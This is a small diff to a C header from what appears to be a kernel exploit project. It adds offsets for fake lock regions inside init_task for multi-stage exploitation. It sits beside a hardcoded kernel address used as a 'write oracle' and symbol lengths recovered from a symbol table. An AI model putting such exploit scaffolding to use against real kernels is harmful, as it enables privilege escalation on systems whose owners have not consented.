@@ -28,6 +28,12 @@
  * alias), used only as a harmless readable 8-byte write oracle. */
 #define MUNCH_BOOTID_ALIAS         0xffffff8002eb5848ULL
 
+/* Disjoint zero 32-byte regions inside init_task for successive same-boot
+ * stages. The first stage's fake lock is dirtied by the chainwalk, so later
+ * stages must not reuse it. */
+#define MUNCH_FAKE_LOCK1_OFF       0x900
+#define MUNCH_FAKE_LOCK2_OFF       0x940
+
 /* Lengths from adjacent symbols in the recovered munch symbol table. */
 #define LEN_SCHEDULE               0xdf8ULL
 #define LEN_SCHED_SETSCHED         0x38ULL
